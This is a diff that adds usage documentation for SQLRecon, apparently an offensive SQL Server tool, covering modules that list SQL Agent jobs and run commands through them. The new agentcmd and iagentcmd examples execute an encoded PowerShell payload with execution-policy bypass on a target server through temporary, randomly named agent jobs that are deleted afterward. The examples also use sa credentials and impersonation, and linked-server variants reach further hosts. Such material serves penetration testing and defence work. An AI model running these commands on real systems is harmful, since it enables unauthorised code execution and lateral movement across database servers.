@@ -269,6 +269,38 @@ Expected output:
 [+] Cleaning up. Deleting DLL, stored procedure and hash from sp_add_trusted_assembly.
 ```
 
+**agentstatus**
+
+`SQLRecon.exe -a Local -s SQL03 -u sa -p Password123 -d master -m agentstatus`
+
+Expected output:
+```
+[+] SQL agent is running on: sql03
+
+[+] Agent Jobs:
+
+job_id | name | enabled | date_created | date_modified |
+---------------------------------------------------------
+0b2cc596-983a-44a4-85fd-722256c10242 | syspolicy_purge_history | 1 | 3/29/2022 2:24:59 PM | 3/29/2022 2:25:00 PM |
+```
+
+**agentcmd**
+
+`SQLRecon.exe -a Local -u sa -p Password123 -s SQL03 -d master -m agentcmd -o "powershell -exec bypass -nop -E SQBFAF..."`
+
+Expected output:
+```
+[+] Executing 'powershell -exec bypass -nop -E SQBFAF...' on sql03:
+
+[+] Setting job_name to: clKZyPng
+
+[+] Setting step_name to: xfjStXtr
+
+[+] Executing Job and waiting for 5 seconds ...
+
+SUCCESS: Deleting job
+```
+
 **impersonate**
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m impersonate`
@@ -459,6 +491,38 @@ Expected output:
 [+] Cleaning up. Deleting DLL, stored procedure and hash from sp_add_trusted_assembly.
 ```
 
+**iagentstatus**
+
+`SQLRecon.exe -a Windows -s SQL03 -d master -m iagentstatus -i sa`
+
+Expected output:
+```
+[+] SQL agent is running on: sql03
+
+[+] Agent Jobs:
+
+job_id | name | enabled | date_created | date_modified |
+---------------------------------------------------------
+0b2cc596-983a-44a4-85fd-722256c10242 | syspolicy_purge_history | 1 | 3/29/2022 2:24:59 PM | 3/29/2022 2:25:00 PM |
+```
+
+**iagentcmd**
+
+`SQLRecon.exe -a Windows -s SQL03 -d master -m iagentcmd -o "powershell -exec bypass -nop -E SQBFAF..."`
+
+Expected output:
+```
+[+] Executing 'powershell -exec bypass -nop -E SQBFAF...' as sa on sql03
+
+[+] Setting job_name to: YJTgARgI
+
+[+] Setting step_name to: kjSwcqxN
+
+[+] Executing Job and waiting for 5 seconds ...
+
+SUCCESS: Deleting job
+```
+
 ## Using Linked SQL Server Modules
 
 **lquery**
@@ -644,4 +708,21 @@ Expected output:
 [+] Disabling CLR integration on SQL02 via sql01:
 
 SUCCESS: Disabled CLR
+```
+
+**lagentstatus**
+
+`SQLRecon.exe -a Windows -s SQL02 -d master -m lagentstatus -l SQL03`
+
+Expected output:
+```
+[+] Getting SQL agent status on sql03 via sql02:
+
+[+] SQL agent is running on: sql03
+
+[+] Agent Jobs: sql03
+
+job_id | name | enabled | date_created | date_modified |
+---------------------------------------------------------
+0b2cc596-983a-44a4-85fd-722256c10242 | syspolicy_purge_history | 1 | 3/29/2022 2:24:59 PM | 3/29/2022 2:25:00 PM |
 ```
